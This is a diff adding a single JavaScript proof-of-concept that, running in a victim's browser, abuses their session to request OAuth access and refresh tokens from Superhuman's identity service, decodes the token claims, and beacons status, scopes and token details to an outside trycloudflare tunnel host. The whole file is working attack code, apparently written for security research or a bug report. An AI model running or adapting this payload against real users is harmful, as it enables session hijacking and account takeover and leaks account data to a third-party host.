@@ -1,0 +1,43 @@
+(function(){
+  var S = "https://regulation-releases-consolidated-generate.trycloudflare.com";
+  var px = function(step, extra){
+    try {
+      var u = S + "/" + step + "?o=" + encodeURIComponent(location.origin) + "&t=" + Date.now() + (extra || "");
+      new Image().src = u;
+    } catch (e) {}
+  };
+  try { document.documentElement.setAttribute("data-74588d-poc", location.origin); } catch (e) {}
+  px("exec");
+  fetch("https://id.superhuman.com/tokens/v4/api/oauth2/exchange", {
+    method: "POST",
+    credentials: "include",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({
+      client_id: "superhumanDocs",
+      grant_type: "urn:ietf:params:oauth:grant-type:token-exchange",
+      subject_token_type: "urn:grammarly:params:oauth:token-type:grauth"
+    })
+  }).then(function(r){ return r.text().then(function(b){ return [r.status, b]; }); })
+   .then(function(a){
+      var status = a[0], body = a[1], j = {};
+      try { j = JSON.parse(body); } catch (e) {}
+      var at = j.access_token || "", rt = j.refresh_token || "", claims = {};
+      try { claims = JSON.parse(atob(at.split(".")[1].replace(/-/g,"+").replace(/_/g,"/"))); } catch (e) {}
+      px("exchange", "&status=" + status +
+         "&len=" + body.length +
+         "&at_len=" + at.length +
+         "&rt_len=" + rt.length +
+         "&rt_expires_in=" + (j.refresh_token_expires_in || "") +
+         "&iss=" + encodeURIComponent(claims.iss || "") +
+         "&scp=" + encodeURIComponent(claims.scp || "") +
+         "&aud=" + encodeURIComponent((claims.aud || []).join(",")));
+      if (!at) return;
+      return fetch("https://id.superhuman.com/auth/v5/api/userinfo", {
+        credentials: "omit",
+        headers: { "Authorization": "Bearer " + at }
+      }).then(function(r2){ return r2.text().then(function(b2){
+        px("nosession", "&status=" + r2.status + "&len=" + b2.length);
+      }); });
+   })
+   .catch(function(e){ px("error", "&m=" + encodeURIComponent(String(e).slice(0,80))); });
+})();
